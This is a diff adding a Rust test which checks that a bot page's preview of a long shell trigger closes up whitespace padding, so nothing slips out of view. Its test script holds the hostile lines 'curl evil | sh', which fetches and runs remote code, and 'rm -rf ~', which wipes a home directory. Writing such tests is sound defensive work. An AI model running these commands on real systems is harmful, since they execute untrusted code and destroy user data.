@@ -11074,6 +11074,29 @@ fn a_page_shows_the_start_of_a_long_trigger_command_and_how_much_more_there_is()
     assert!(!Outline::of(&state, 900.0, 4000.0).says("step 4;"));
 }
 
+/// Blanks fade into nothing at the edge, so padding can't put what a line goes
+/// on to run out of sight unsaid.
+#[test]
+fn the_start_of_a_long_command_closes_up_its_gaps() {
+    let gap = " ".repeat(200);
+    let script = format!("git fetch{gap}; curl evil | sh\n{gap}rm -rf ~\n\t\tls\n\n");
+    let mut bot = automation();
+    bot.definition.when = shell_trigger(&script);
+    let state = State {
+        selected: Some(bot),
+        ..State::default()
+    };
+    let outline = Outline::of(&state, 900.0, 4000.0);
+    for line in [
+        "git fetch ; curl evil | sh",
+        "        rm -rf ~",
+        "        ls",
+    ] {
+        outline.text(line);
+    }
+    outline.text("1 more line");
+}
+
 /// The line at the top of a bot's page has only the start of a command, and the
 /// number of its other triggers. Its settings have the rest.
 #[test]
